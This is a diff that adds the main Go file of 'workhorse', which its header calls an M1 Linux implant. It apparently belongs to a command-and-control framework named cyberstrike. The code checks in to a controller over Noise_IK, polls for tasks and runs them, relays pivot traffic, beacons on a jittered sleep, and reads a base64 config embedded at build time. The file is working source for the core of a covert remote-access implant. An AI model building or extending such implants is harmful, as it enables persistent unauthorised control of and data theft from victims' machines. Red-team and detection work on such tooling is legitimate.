@@ -1,0 +1,225 @@
+// Command workhorse is the minimal M1 Linux implant: Noise_IK check-in,
+// poll-based task pull and five read-only native capabilities.
+package main
+
+import (
+	"context"
+	"encoding/base64"
+	"errors"
+	"flag"
+	"fmt"
+	"log/slog"
+	"math/rand"
+	"os"
+	"os/signal"
+	"syscall"
+	"time"
+
+	"google.golang.org/protobuf/proto"
+	"google.golang.org/protobuf/types/known/timestamppb"
+
+	pb "github.com/cyberstrike/cyberstrike/gen/go/cyberstrike/v1"
+	"github.com/cyberstrike/cyberstrike/internal/provision"
+	"github.com/cyberstrike/cyberstrike/internal/wire"
+)
+
+// embeddedConfigB64 is injected by the Builder with -ldflags -X.
+var embeddedConfigB64 string
+
+func main() {
+	configPath := flag.String("config", "", "path to implant config (default: embedded config, or implant.json)")
+	flag.Parse()
+	logger := slog.New(slog.NewTextHandler(os.Stderr, &slog.HandlerOptions{Level: slog.LevelInfo}))
+	cfg, err := loadImplantConfig(*configPath)
+	if err != nil {
+		logger.Error("load config failed", "err", err)
+		os.Exit(1)
+	}
+	if cfg.KillDateReached(time.Now()) {
+		logger.Error("kill date reached", "kill_date_unix", cfg.KillDateUnix)
+		os.Exit(1)
+	}
+	client, err := newImplantClient(cfg)
+	if err != nil {
+		logger.Error("init client failed", "err", err)
+		os.Exit(1)
+	}
+	ctx, stop := signal.NotifyContext(context.Background(), os.Interrupt, syscall.SIGTERM)
+	defer stop()
+	if err := run(ctx, client, logger); err != nil {
+		logger.Error("implant exited", "err", err)
+		os.Exit(1)
+	}
+}
+
+func run(ctx context.Context, c *implantClient, logger *slog.Logger) error {
+	ring := newExecutedRing(128)
+	pivots := newImplantPivot(logger)
+	var pending []*pb.TaskResult
+	backoff := time.Second
+	const maxBackoff = 15 * time.Second
+
+	for {
+		if ctx.Err() != nil {
+			return nil
+		}
+		if c.cfg.KillDateReached(time.Now()) {
+			return errors.New("implant: kill date reached")
+		}
+		if c.sessionID == "" {
+			if err := c.handshake(ctx); err != nil {
+				if ctx.Err() != nil {
+					return nil
+				}
+				logger.Warn("handshake failed", "err", err, "retry_in", backoff.String())
+				if !sleepCtx(ctx, backoff) {
+					return nil
+				}
+				backoff *= 2
+				if backoff > maxBackoff {
+					backoff = maxBackoff
+				}
+				continue
+			}
+			backoff = time.Second
+			logger.Info("session established", "session_id", c.sessionID, "transport", "ready")
+		}
+
+		bundle, err := buildPollBundle(c, pending, pivots.DrainOutbound(32, 256<<10))
+		if err != nil {
+			return err
+		}
+		resp, err := c.poll(ctx, bundle)
+		if errors.Is(err, errTransportLost) {
+			logger.Warn("transport lost; re-handshaking")
+			pivots.CloseAll()
+			c.resetTransport()
+			continue
+		}
+		if err != nil {
+			if ctx.Err() != nil {
+				return nil
+			}
+			logger.Warn("poll failed", "err", err)
+			if !sleepCtx(ctx, time.Second) {
+				return nil
+			}
+			continue
+		}
+		pending = nil
+
+		for _, frame := range resp.GetFrames() {
+			if frame.GetHeader().GetType() == pb.FrameType_FRAME_TYPE_PIVOT {
+				if err := pivots.HandleFrame(frame); err != nil {
+					logger.Warn("pivot frame failed", "err", err)
+				}
+				continue
+			}
+			if frame.GetHeader().GetType() != pb.FrameType_FRAME_TYPE_TASK {
+				continue
+			}
+			var dispatch pb.TaskDispatch
+			if err := proto.Unmarshal(frame.GetPayload(), &dispatch); err != nil {
+				logger.Warn("bad task dispatch", "err", err)
+				continue
+			}
+			if cached := ring.Get(dispatch.GetTaskId()); cached != nil {
+				pending = append(pending, cached)
+				continue
+			}
+			result := executeTask(dispatch.GetTaskId(), dispatch.GetCapabilityId(), dispatch.GetParams())
+			ring.Put(result)
+			pending = append(pending, result)
+			logger.Info("task executed", "task_id", dispatch.GetTaskId(), "capability", dispatch.GetCapabilityId(),
+				"error_code", result.GetErrorCode().String())
+		}
+
+		if len(pending) > 0 || pivots.Active() > 0 || pivots.Pending() {
+			if !sleepCtx(ctx, 50*time.Millisecond) {
+				return nil
+			}
+		} else if !sleepCtx(ctx, jitteredSleep(c)) {
+			return nil
+		}
+	}
+}
+
+func buildPollBundle(c *implantClient, pending []*pb.TaskResult, pivotFrames []*pb.Frame) (*pb.FrameBundle, error) {
+	bundle := &pb.FrameBundle{Version: wire.BundleVersion}
+	hb := &pb.Heartbeat{
+		SessionId: c.sessionID, SleepSec: c.sleepSec, JitterPct: c.jitterPct,
+		SentAt: timestamppb.Now(), AgentVersion: agentVersion,
+	}
+	hbPayload, err := wire.MarshalDeterministic(&pb.ControlMessage{Body: &pb.ControlMessage_Heartbeat{Heartbeat: hb}})
+	if err != nil {
+		return nil, err
+	}
+	bundle.Frames = append(bundle.Frames, &pb.Frame{
+		Header: &pb.FrameHeader{
+			Version: wire.FrameVersion, Type: pb.FrameType_FRAME_TYPE_CONTROL,
+			Priority: pb.FramePriority_FRAME_PRIORITY_P0, Sequence: 1, PayloadSize: uint32(len(hbPayload)),
+		},
+		Payload: hbPayload,
+	})
+	for i, res := range pending {
+		payload, err := wire.MarshalDeterministic(res)
+		if err != nil {
+			return nil, err
+		}
+		bundle.Frames = append(bundle.Frames, &pb.Frame{
+			Header: &pb.FrameHeader{
+				Version: wire.FrameVersion, Type: pb.FrameType_FRAME_TYPE_TASK,
+				Priority: pb.FramePriority_FRAME_PRIORITY_TASK_RESULT, Sequence: uint64(i + 2),
+				TaskId: res.GetTaskId(), PayloadSize: uint32(len(payload)),
+			},
+			Payload: payload,
+		})
+	}
+	bundle.Frames = append(bundle.Frames, pivotFrames...)
+	return bundle, nil
+}
+
+func jitteredSleep(c *implantClient) time.Duration {
+	base := time.Duration(c.sleepSec) * time.Second
+	if base <= 0 {
+		base = time.Second
+	}
+	if base < 200*time.Millisecond {
+		base = 200 * time.Millisecond
+	}
+	jitter := time.Duration(c.jitterPct) * base / 100
+	if jitter <= 0 {
+		return base
+	}
+	delta := time.Duration(rand.Int63n(int64(2*jitter)+1)) - jitter
+	d := base + delta
+	if d < 100*time.Millisecond {
+		d = 100 * time.Millisecond
+	}
+	return d
+}
+
+func sleepCtx(ctx context.Context, d time.Duration) bool {
+	timer := time.NewTimer(d)
+	defer timer.Stop()
+	select {
+	case <-ctx.Done():
+		return false
+	case <-timer.C:
+		return true
+	}
+}
+
+func loadImplantConfig(path string) (provision.ImplantConfig, error) {
+	if path != "" {
+		return provision.LoadConfig(path)
+	}
+	if embeddedConfigB64 != "" {
+		raw, err := base64.StdEncoding.DecodeString(embeddedConfigB64)
+		if err != nil {
+			return provision.ImplantConfig{}, fmt.Errorf("implant: decode embedded config: %w", err)
+		}
+		return provision.ParseConfig(raw)
+	}
+	return provision.LoadConfig("implant.json")
+}
